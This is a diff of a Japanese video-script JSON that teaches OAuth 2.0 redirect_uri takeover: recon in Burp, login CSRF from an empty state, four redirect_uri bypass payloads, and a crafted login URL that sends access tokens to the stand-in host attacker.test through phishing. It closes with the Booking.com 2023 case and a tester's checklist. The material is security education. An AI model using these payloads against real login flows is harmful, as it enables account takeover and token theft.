@@ -8,60 +8,106 @@
       "series": "OAUTH 2.0",
       "eyebrow": "REDIRECT URI TAKEOVER",
       "title": "ログインを乗っ取るまで",
-      "chips": ["redirect_uri", "state", "乗っ取り"],
+      "chips": [
+        "redirect_uri",
+        "state",
+        "乗っ取り"
+      ],
       "narration": "オーオースのソーシャルログインは、リダイレクトユーアールアイの検証不備で乗っ取られることがあります。最初のリクエストから、トークンが攻撃者に渡るまでを、実際の手順で追います。",
-      "captions": ["OAuthログインを乗っ取るまで", "redirect_uri の検証不備を例に", "最初の要求から乗っ取りまで"]
+      "captions": [
+        "OAuthログインを乗っ取るまで",
+        "redirect_uri の検証不備を例に",
+        "最初の要求から乗っ取りまで"
+      ]
     },
     {
       "title": "最初のリクエストを見る",
-      "chips": ["偵察"],
+      "chips": [
+        "偵察"
+      ],
       "eyebrow": "RECON",
       "log": {
         "head": "Burp Proxy · GET /authorize",
         "rows": [
           "response_type=token  client_id=1a2b3c",
-          {"t": "redirect_uri=https://client.example/callback", "hl": true},
+          {
+            "t": "redirect_uri=https://client.example/callback",
+            "hl": true
+          },
           "scope=openid  state=（空）"
         ]
       },
       "narration": "「グーグルでログイン」を押すと、最初にこのリクエストが出ます。手がかりは三つ。戻り先を指定するリダイレクトユーアールアイ。トークンを直接返す、レスポンスタイプのトークン。そして、ステートが空であること。順に見ていきます。",
-      "captions": ["最初の /authorize を確認", "redirect_uri が戻り先を指定", "response_type=token", "state が空"]
+      "captions": [
+        "最初の /authorize を確認",
+        "redirect_uri が戻り先を指定",
+        "response_type=token",
+        "state が空"
+      ]
     },
     {
       "title": "なぜ state が空だと危ないか",
-      "chips": ["state = CSRF対策"],
+      "chips": [
+        "state = CSRF対策"
+      ],
       "eyebrow": "WHY IT MATTERS",
       "chars": "hacker",
       "note": "<b>state</b> は CSRF 対策の合言葉。ログインを<b>始めたブラウザ</b>と、戻ってきた応答を結びつける値。<br>空や未検証だと、攻撃者が自分で始めたログインの途中リンクを被害者に踏ませ、<b>被害者のアカウントに攻撃者のSNSを連携</b>できる（＝ログインの CSRF）。",
       "narration": "まずステートから。これはシーエスアールエフ対策の合言葉で、ログインを始めたブラウザと、戻ってきた応答を結びつける値です。これが空だったり、確かめられていないと、攻撃者が自分で始めたログインの途中のリンクを、被害者に踏ませられます。すると、被害者のアカウントに、攻撃者のソーシャルアカウントが連携されてしまう。これが、ログインのシーエスアールエフです。",
-      "captions": ["state は CSRF 対策の合言葉", "始めたブラウザと戻りを結ぶ", "空だと攻撃者のログインを踏ませられる", "被害者に攻撃者を連携できる"]
+      "captions": [
+        "state は CSRF 対策の合言葉",
+        "始めたブラウザと戻りを結ぶ",
+        "空だと攻撃者のログインを踏ませられる",
+        "被害者に攻撃者を連携できる"
+      ]
     },
     {
       "title": "なぜ redirect_uri を狙えるか",
-      "chips": ["仕組み"],
+      "chips": [
+        "仕組み"
+      ],
       "eyebrow": "WHY IT MATTERS",
-      "diagram": {"cable_label": "redirect_uri はここを通る", "branch": false},
+      "diagram": {
+        "cable_label": "redirect_uri はここを通る",
+        "branch": false
+      },
       "narration": "次がリダイレクトユーアールアイ。コードやトークンは、プロバイダーからブラウザを経由して、この戻り先へ届きます。つまり値はブラウザを通る、攻撃者が見て書き換えられる位置にあるのです。検証が甘ければ、届け先を別の場所に変えられます。",
-      "captions": ["値はブラウザを経由して届く", "だから書き換えられる位置にある", "検証が甘いと届け先を変えられる"]
+      "captions": [
+        "値はブラウザを経由して届く",
+        "だから書き換えられる位置にある",
+        "検証が甘いと届け先を変えられる"
+      ]
     },
     {
       "title": "何を試すか",
-      "chips": ["手口"],
+      "chips": [
+        "手口"
+      ],
       "eyebrow": "WHAT TO TRY",
       "note": "<b>redirect_uri の崩し方</b><div class=\"tlist\"><div><span class=\"n\">①</span>パス追加：<code>…/callback</code> の後ろに <code>/..</code> やクエリを足す（前方一致だけの検証を抜く）</div><div><span class=\"n\">②</span>別ホスト連結：<code>…/callback&@attacker.test</code></div><div><span class=\"n\">③</span>重複：<code>redirect_uri=…&redirect_uri=attacker.test</code></div><div><span class=\"n\">④</span>localhost 始まり：<code>https://localhost.attacker.test</code></div><div class=\"chk\">見るのは <b>応答の 302 の転送先</b>が自分側に変わるか</div></div>",
       "narration": "崩し方は主に四つです。一つ、承認済みのパスの後ろに、スラッシュ・ドットやクエリを足す。前方一致だけの検証はこれで抜けます。二つ、承認済みドメインで始めたまま、末尾に別のホストをつなげる。三つ、リダイレクトユーアールアイを二つ重ねて、どちらが採用されるかを突く。四つ、ローカルホストで始まる値が本番で通る場合、ローカルホスト・ドット・攻撃者ドメインを試す。確かめるのは、応答の三百二の転送先が、自分のサーバーに変わるかどうかです。",
-      "captions": ["崩し方は主に4つ", "①パス追加 ②別ホスト連結", "③重複 ④localhost始まり", "302の転送先が自分に変わるか"]
+      "captions": [
+        "崩し方は主に4つ",
+        "①パス追加 ②別ホスト連結",
+        "③重複 ④localhost始まり",
+        "302の転送先が自分に変わるか"
+      ]
     },
     {
       "title": "試す：別ホスト連結",
-      "chips": ["検証"],
+      "chips": [
+        "検証"
+      ],
       "eyebrow": "TAMPER",
       "chars": "hacker",
       "log": {
         "head": "Burp Repeater · GET /authorize",
         "rows": [
           "response_type=token  client_id=1a2b3c",
-          {"t": "redirect_uri=https://client.example/callback", "hl": true}
+          {
+            "t": "redirect_uri=https://client.example/callback",
+            "hl": true
+          }
         ],
         "edit": {
           "before": "redirect_uri=https://client.example/callback",
@@ -70,11 +116,45 @@
         }
       },
       "narration": "ここでは二つ目、別ホスト連結を、バープのリピーターで試します。承認済みのドメインで始めたまま、末尾に攻撃者のホストを足す。緑が足した部分です。前方一致だけの検証なら、この値がそのまま受理されます。",
-      "captions": ["②別ホスト連結を試す", "承認済みで始めたまま", "末尾に攻撃者ホストを連結（緑）", "前方一致だけなら受理される"]
+      "captions": [
+        "②別ホスト連結を試す",
+        "承認済みで始めたまま",
+        "末尾に攻撃者ホストを連結（緑）",
+        "前方一致だけなら受理される"
+      ]
+    },
+    {
+      "title": "攻撃者はこう仕掛ける",
+      "chips": [
+        "配送"
+      ],
+      "eyebrow": "HOW IT'S DELIVERED",
+      "chars": "hacker",
+      "log": {
+        "head": "被害者に送られるログインURL",
+        "rows": [
+          "https://provider.example/authorize?",
+          "response_type=token&client_id=1a2b3c",
+          {
+            "t": "redirect_uri=https://client.example/callback&@attacker.test",
+            "hl": true
+          }
+        ]
+      },
+      "note": "<div class=\"tlist\"><div><span class=\"n\">①</span>改ざんした redirect_uri で <b>ログインURL</b> を 1 本組み立てる</div><div><span class=\"n\">②</span>その 1 本のリンクを <b>DM・メール・偽ページ</b>で被害者に送る</div><div><span class=\"n\">③</span>被害者は Google にログイン済み → 踏むと <code>#access_token</code> が <b>attacker.test</b> に届く</div></div>",
+      "narration": "攻撃者の仕掛けは単純です。まず、改ざんしたリダイレクトユーアールアイを使って、ログインのURLを一本組み立てます。あとは、そのリンクを、ディーエムやメール、偽のページで被害者に送るだけ。被害者はすでにグーグルにログイン済みなので、リンクを踏むと同意も自動で通り、トークンがフラグメントに乗って、攻撃者のサイトに届きます。攻撃者のページには、そのフラグメントを読んで記録する、小さなスクリプトが置いてあります。",
+      "captions": [
+        "攻撃者の仕掛けは単純",
+        "改ざんしたredirect_uriでログインURLを作る",
+        "DM・メール・偽ページで送る",
+        "踏むとトークンがattacker.testへ"
+      ]
     },
     {
       "title": "結果：トークンが攻撃者へ",
-      "chips": ["成立"],
+      "chips": [
+        "成立"
+      ],
       "eyebrow": "TOKEN THEFT",
       "chars": "both",
       "diagram": {
@@ -83,24 +163,43 @@
         "branch_label": "改ざんした redirect_uri",
         "attacker_label": "attacker.test"
       },
-      "narration": "被害者がこのリンクを踏むと、ログイン自体は本物のグーグルで完了します。ところがトークンは、改ざんした戻り先へ送られます。レスポンスタイプがトークンの場合、値はユーアールエルのフラグメントに乗るので、攻撃者のページのスクリプトが、そのまま読み取れます。これで攻撃者は、被害者としてログインできてしまう。乗っ取りの成立です。",
-      "captions": ["被害者がリンクを踏む", "ログインは本物のGoogleで完了", "トークンは改ざんした先へ", "フラグメントを読んで乗っ取り"]
+      "narration": "被害者が、いま作った細工のログインリンクを踏むと、ログイン自体は本物のグーグルで完了します。ところがトークンは、改ざんした戻り先、つまり攻撃者のサイトへ送られます。レスポンスタイプがトークンなので、値はユーアールエルのフラグメントに乗り、攻撃者のページのスクリプトが、そのまま読み取れます。これで攻撃者は、被害者としてログインできてしまう。乗っ取りの成立です。",
+      "captions": [
+        "送った細工リンクを被害者が踏む",
+        "ログインは本物のGoogleで完了",
+        "トークンは攻撃者のサイトへ",
+        "フラグメントを読んで乗っ取り"
+      ]
     },
     {
       "title": "現実では：Booking.com",
-      "chips": ["実例"],
+      "chips": [
+        "実例"
+      ],
       "eyebrow": "REAL WORLD",
       "note": "<b>Booking.com（Salt Labs, 2023）</b>：Facebookログインで、登録されていたのは origin だけ。パスは自由に変えられ、さらに同ドメインのオープンリダイレクトを踏み台に。<code>response_type=code,token</code> にして、フラグメントで両方を奪取。Booking アカウントで入れる Kayak にも波及した。",
       "narration": "これは実際の事例があります。二千二十三年のブッキングドットコム。フェイスブックログインで、登録されていたのはドメインだけで、パスは自由に変えられました。さらに同じドメイン内のオープンリダイレクトを踏み台にして、レスポンスタイプをコード・トークンにし、フラグメントで両方を奪取。ブッキングのアカウントで入れるカヤックにも、被害が広がっています。",
-      "captions": ["これは実際に起きた", "Booking.com はパスだけ変えられた", "同ドメインの踏み台と組み合わせ", "Kayak にも波及"]
+      "captions": [
+        "これは実際に起きた",
+        "Booking.com はパスだけ変えられた",
+        "同ドメインの踏み台と組み合わせ",
+        "Kayak にも波及"
+      ]
     },
     {
       "title": "チェックリスト",
-      "chips": ["まとめ"],
+      "chips": [
+        "まとめ"
+      ],
       "eyebrow": "CHECKLIST",
       "note": "<div class=\"tlist\"><div><span class=\"n\">1</span><b>redirect_uri</b>：①パス追加 ②別ホスト連結 ③重複 ④localhost を試し、302 の転送先を見る</div><div><span class=\"n\">2</span><b>state</b>：空・未検証なら CSRF の入口</div><div><span class=\"n\">3</span><b>scope</b>：同意より広がっていないか</div></div>",
       "narration": "まとめです。リダイレクトユーアールアイは、パス追加、別ホスト連結、重複、ローカルホストの四つを試し、転送先が変わるかを見る。ステートは、空や未検証ならシーエスアールエフの入口。スコープは、同意した範囲より広がっていないか。この三点を押さえれば、オーオースの入口の弱点は、だいたいカバーできます。",
-      "captions": ["チェックは3点", "redirect_uri の4つの崩し方", "state=空はCSRFの入口", "scopeの広がりも確認"]
+      "captions": [
+        "チェックは3点",
+        "redirect_uri の4つの崩し方",
+        "state=空はCSRFの入口",
+        "scopeの広がりも確認"
+      ]
     }
   ]
 }
